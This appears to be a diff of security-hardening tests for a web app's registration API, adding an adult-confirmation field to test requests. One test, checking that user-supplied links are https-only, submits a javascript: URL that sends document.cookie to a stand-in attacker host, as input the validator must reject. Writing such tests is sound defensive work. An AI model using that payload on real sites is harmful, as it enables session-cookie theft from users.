@@ -16,7 +16,7 @@ async function registeredBetter() {
   const agent = request.agent(app);
   const res = await agent
     .post('/api/auth/register/better')
-    .send({ fullName: 'Hardening Test', phone: `0941000000${counter}`, pin: '1234' });
+    .send({ fullName: 'Hardening Test', phone: `0941000000${counter}`, pin: '1234', confirmAdult: true });
   return { agent, userId: res.body.user.id, cookies: res.headers['set-cookie'] };
 }
 
@@ -165,7 +165,7 @@ describe('User-supplied links must be https (ASVS 5.1.3)', () => {
     const res = await request(app).post('/api/auth/register/boardman').send({
       fullName: 'Link Test',
       phone: '09420000001',
-      pin: '1234',
+      pin: '1234', confirmAdult: true,
       businessLocation: 'Lagos',
       kycDocumentUrl: 'javascript:fetch("https://evil.example/?c="+document.cookie)',
     });
@@ -177,7 +177,7 @@ describe('User-supplied links must be https (ASVS 5.1.3)', () => {
     const res = await request(app).post('/api/auth/register/boardman').send({
       fullName: 'Link Test',
       phone: '09420000002',
-      pin: '1234',
+      pin: '1234', confirmAdult: true,
       businessLocation: 'Lagos',
       kycDocumentUrl: 'https://storage.example.com/kyc/doc.pdf',
     });
